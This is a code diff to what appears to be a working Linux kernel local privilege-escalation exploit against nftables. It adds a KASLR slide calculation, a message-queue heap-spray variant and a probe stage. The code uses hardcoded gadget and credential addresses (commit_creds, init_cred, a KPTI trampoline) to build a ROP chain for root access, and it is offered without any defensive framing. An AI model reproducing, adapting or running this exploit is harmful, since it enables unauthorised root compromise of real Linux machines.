@@ -564,7 +564,16 @@ static void add_module_output_candidates(const char *dir) {
 }
 
 static void stream_update(int s, uint64_t ptr) {
-    msg_update(g_qid, g_stream_mid[s], ptr);
+
+    if (getenv("ALLUPD")) {
+        struct msgbuf80 r, mm;
+        for (int t = 1; t <= MAX_SPRAY; t++) {
+            if (msgrcv(g_qid, &r, MSG_TEXT_SZ, t, IPC_NOWAIT) < 0) continue;
+            msg_make_ptr(&mm, (long)t, ptr);
+            msgsnd(g_qid, &mm, MSG_TEXT_SZ, 0);
+        }
+        return;
+    }    msg_update(g_qid, g_stream_mid[s], ptr);
 }
 
 struct item_rd {
@@ -1560,13 +1569,16 @@ static void build_auto_sections(const char *spec) {
  *   ret addr  = rsp+0x130  ->  regs+0x108  ->  dreg 66
  * nft_immediate_eval: regs + dreg*4 <- expr+8 (16 bytes), dreg unchecked.
  */
-#define ADDR_POP_RDI      0xffffffff810038b4ULL
-#define ADDR_INIT_CRED    0xffffffff82ba8520ULL
-#define ADDR_COMMIT_CREDS 0xffffffff8110ce80ULL
-#define ADDR_KPTI_TRAMP   0xffffffff81e010b0ULL  /* mov rdi,rsp ; push iret frame */
-#define ADDR_NFT_IMM_OPS  0xffffffff823342c0ULL  /* key[0]=eval, key[2]=size(0x20) */
-#define ADDR_MARKER_STR   0xffffffff82000000ULL  /* "initcall_blacklist" at .rodata start */
-#define ADDR_INIT_TASK    0xffffffff82b89a40ULL
+/* All static addresses are relative to _text = 0xffffffff81000000 at slide 0;
+   g_slide comes from KBASE env so the chain survives per-boot KASLR. */
+static uint64_t g_slide = 0;
+#define ADDR_POP_RDI      (0xffffffff810038b4ULL + g_slide)
+#define ADDR_INIT_CRED    (0xffffffff82ba8520ULL + g_slide)
+#define ADDR_COMMIT_CREDS (0xffffffff8110ce80ULL + g_slide)
+#define ADDR_KPTI_TRAMP   (0xffffffff81e010b0ULL + g_slide)  /* mov rdi,rsp ; push iret frame */
+#define ADDR_NFT_IMM_OPS  (0xffffffff823342c0ULL + g_slide)  /* key[0]=eval, key[2]=size(0x20) */
+#define ADDR_MARKER_STR   (0xffffffff82000000ULL + g_slide)  /* "initcall_blacklist" at .rodata start */
+#define ADDR_INIT_TASK    (0xffffffff82b89a40ULL + g_slide)
 
 #define O_TASKS   1112
 #define O_COMM    1872
@@ -1666,6 +1678,8 @@ static void send_probe_packet(void) {
 }
 
 int main(void) {
+    if (getenv("KBASE"))
+        g_slide = strtoull(getenv("KBASE"), NULL, 0) - 0xffffffff81000000ULL;
     setbuf(stdout, NULL); setbuf(stderr, NULL);
     select_markers();
     int K = getenv("NSTREAM") ? atoi(getenv("NSTREAM")) : 1;
@@ -1879,57 +1893,76 @@ int main(void) {
 
     int *stream_mid = calloc(K, sizeof(int));
     struct msgbuf80 m;
-    int sprayed = 0, mapped = 0;
-    uint64_t t_spray = now_us();
-    int last_mapped = 0;
-    while (sprayed < MAX_SPRAY && mapped < K) {
-        int id = sprayed;
-        uint64_t mptr = kbase + g_markers[id].off;
-        msg_make_ptr(&m, id + 1, mptr);
-        if (msgsnd(qid, &m, MSG_TEXT_SZ, 0) < 0) err(1, "msgsnd spray %d", id);
-        sprayed++;
-        struct map_ctx mc = { .smid = stream_mid, .sprayed = sprayed };
-        getrule_dump(nf, &g_seq, map_cb, &mc);
-        mapped = 0; for (int i = 0; i < K; i++) if (stream_mid[i]) mapped++;
-        if (mapped != last_mapped) {
-            printf("[*] spray=%d mapped=%d/%d\n", sprayed, mapped, K);
-            last_mapped = mapped;
-        }
-        if ((sprayed & 7) == 0 && mapped < K) usleep(10000);
-    }
-    if (mapped < K) errx(1, "could not map all streams (%d/%d)", mapped, K);
-    printf("[*] dispatch ready in %.1f ms\n", (now_us() - t_spray) / 1000.0);
-
     int *working = calloc(K, sizeof(int));
     int nworking = 0;
-    for (int i = 0; i < K; i++) {
-        int base = 500 + i * 8;
-        int ok = 0;
-        for (int t = 0; t < 8 && base + t < g_nmarkers; t++) {
-            int vid = base + t;
-            uint64_t vptr = kbase + g_markers[vid].off;
-            msg_update(qid, stream_mid[i], vptr);
-            struct verify_ctx vc = { .handle = g_handles[i],
-                                     .s = g_markers[vid].s,
-                                     .l = (int)strlen(g_markers[vid].s) + 1,
-                                     .ok = 0 };
-            getrule_dump(nf, &g_seq, verify_cb, &vc);
-            if (vc.ok) { ok = 1; break; }
+    const char *allupd = getenv("ALLUPD");
+    if (allupd) {
+        uint64_t pb = strtoull(allupd, NULL, 0);
+        int sent = 0;
+        for (int id = 0; id < MAX_SPRAY; id++) {
+            msg_make_ptr(&m, id + 1, pb);
+            if (msgsnd(qid, &m, MSG_TEXT_SZ, IPC_NOWAIT) == 0) sent++;
         }
-        if (ok) {
-            working[i] = 1; nworking++;
-        } else {
-            struct msgbuf80 r;
-            if (msgrcv(qid, &r, MSG_TEXT_SZ, stream_mid[i], 0) < 0)
-                err(1, "msgrcv cleanup");
-            stream_mid[i] = 0;
+        printf("[*] allupd: %d/%d msgs point at %016llx\n", sent, MAX_SPRAY,
+               (unsigned long long)pb);
+        stream_mid[0] = 1; working[0] = 1; nworking = 1;
+        g_working = working; g_stream_mid = stream_mid; g_nworking = 1;
+        g_safe_marker = pb;
+    } else {
+        int *stream_mid = calloc(K, sizeof(int));
+        struct msgbuf80 m;
+        int sprayed = 0, mapped = 0;
+        uint64_t t_spray = now_us();
+        int last_mapped = 0;
+        while (sprayed < MAX_SPRAY && mapped < K) {
+            int id = sprayed;
+            uint64_t mptr = kbase + g_markers[id].off;
+            msg_make_ptr(&m, id + 1, mptr);
+            if (msgsnd(qid, &m, MSG_TEXT_SZ, 0) < 0) err(1, "msgsnd spray %d", id);
+            sprayed++;
+            struct map_ctx mc = { .smid = stream_mid, .sprayed = sprayed };
+            getrule_dump(nf, &g_seq, map_cb, &mc);
+            mapped = 0; for (int i = 0; i < K; i++) if (stream_mid[i]) mapped++;
+            if (mapped != last_mapped) {
+                printf("[*] spray=%d mapped=%d/%d\n", sprayed, mapped, K);
+                last_mapped = mapped;
+            }
+            if ((sprayed & 7) == 0 && mapped < K) usleep(10000);
         }
-    }
-    printf("[+] verified %d/%d streams updatable\n", nworking, K);
-    if (!nworking) errx(1, "no updatable streams in current slab");
+        if (mapped < K) errx(1, "could not map all streams (%d/%d)", mapped, K);
+        printf("[*] dispatch ready in %.1f ms\n", (now_us() - t_spray) / 1000.0);
 
-    g_working = working; g_stream_mid = stream_mid; g_nworking = nworking;
-    g_safe_marker = kbase + g_markers[0].off;
+        int *working = calloc(K, sizeof(int));
+        int nworking = 0;
+        for (int i = 0; i < K; i++) {
+            int base = 500 + i * 8;
+            int ok = 0;
+            for (int t = 0; t < 8 && base + t < g_nmarkers; t++) {
+                int vid = base + t;
+                uint64_t vptr = kbase + g_markers[vid].off;
+                msg_update(qid, stream_mid[i], vptr);
+                struct verify_ctx vc = { .handle = g_handles[i],
+                                         .s = g_markers[vid].s,
+                                         .l = (int)strlen(g_markers[vid].s) + 1,
+                                         .ok = 0 };
+                getrule_dump(nf, &g_seq, verify_cb, &vc);
+                if (vc.ok) { ok = 1; break; }
+            }
+            if (ok) {
+                working[i] = 1; nworking++;
+            } else {
+                struct msgbuf80 r;
+                if (msgrcv(qid, &r, MSG_TEXT_SZ, stream_mid[i], 0) < 0)
+                    err(1, "msgrcv cleanup");
+                stream_mid[i] = 0;
+            }
+        }
+        printf("[+] verified %d/%d streams updatable\n", nworking, K);
+        if (!nworking) errx(1, "no updatable streams in current slab");
+
+        g_working = working; g_stream_mid = stream_mid; g_nworking = nworking;
+        g_safe_marker = kbase + g_markers[0].off;
+    }
 
     if (getenv("MODE") && !strcmp(getenv("MODE"), "lpe")) {
         /* ---- sanity: fixed addresses must match this boot ---- */
@@ -1938,8 +1971,13 @@ int main(void) {
         kread_buf(ADDR_POP_RDI, gb, 2, 0);
         printf("[*] check: nft_immediate_ops[0]=%016llx gadget=%02x%02x\n",
                (unsigned long long)ev, gb[0], gb[1]);
-        if (ev != 0xffffffff81aa0bd0ULL || gb[0] != 0x5f || gb[1] != 0xc3)
+        if (ev != 0xffffffff81aa0bd0ULL + g_slide || gb[0] != 0x5f || gb[1] != 0xc3)
             errx(1, "address layout mismatch (slide?) - abort");
+        if (getenv("STAGE") && !strcmp(getenv("STAGE"), "probe")) {
+            printf("[+] PROBE_OK base=%016llx\n",
+                   (unsigned long long)(0xffffffff81000000ULL + g_slide));
+            exit(0);
+        }
 
         /* ---- 1. walk to our task -> netns -> nftables_pernet -> table "fb" ---- */
         uint64_t t = ADDR_INIT_TASK, me = 0;
